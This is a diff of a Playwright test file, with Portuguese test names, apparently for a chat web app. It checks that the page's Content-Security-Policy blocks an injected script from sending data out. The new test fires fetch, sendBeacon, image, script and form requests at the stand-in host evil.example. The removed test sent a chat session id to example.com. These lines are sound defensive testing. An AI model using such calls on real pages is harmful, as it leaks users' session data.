@@ -35,15 +35,41 @@ test("a política de conteúdo vale para a página inteira, sem nenhuma violaç�
   expect(violations).toEqual([]);
 });
 
-test("nada que um script injetado mande sai da nossa origem", async ({ page, home }) => {
+test("fetch, beacon, imagem, formulário e script de fora são barrados", async ({
+  page,
+  context,
+  home,
+}) => {
+  // Navegar para outro endereço fica de fora: nenhuma diretiva impede (ver next.config.mjs).
+  const escaped: string[] = [];
+  await context.route("https://evil.example/**", (route) => {
+    escaped.push(route.request().url());
+    return route.fulfill({ body: "ok", headers: { "Access-Control-Allow-Origin": "*" } });
+  });
   await page.goto(home);
-  const leaked = await page.evaluate(() =>
-    fetch("https://example.com/?s=" + sessionStorage.getItem("chat_session_id")).then(
-      () => true,
-      () => false
-    )
-  );
-  expect(leaked).toBe(false);
+
+  const blocked = await page.evaluate(async () => {
+    const violations: string[] = [];
+    document.addEventListener("securitypolicyviolation", (event) =>
+      violations.push(event.effectiveDirective)
+    );
+    await fetch("https://evil.example/fetch").catch(() => {});
+    navigator.sendBeacon("https://evil.example/beacon", "s");
+    new Image().src = "https://evil.example/image";
+    const script = Object.assign(document.createElement("script"), {
+      src: "https://evil.example/script.js",
+    });
+    const form = Object.assign(document.createElement("form"), {
+      action: "https://evil.example/form",
+    });
+    document.body.append(script, form);
+    form.submit();
+    await new Promise((resolve) => setTimeout(resolve, 200));
+    return violations.sort();
+  });
+
+  expect(blocked).toEqual(["connect-src", "connect-src", "form-action", "img-src", "script-src-elem"]);
+  expect(escaped).toEqual([]);
 });
 
 test("marcação dentro de uma resposta aparece como texto", async ({ page, api, copy, home }) => {
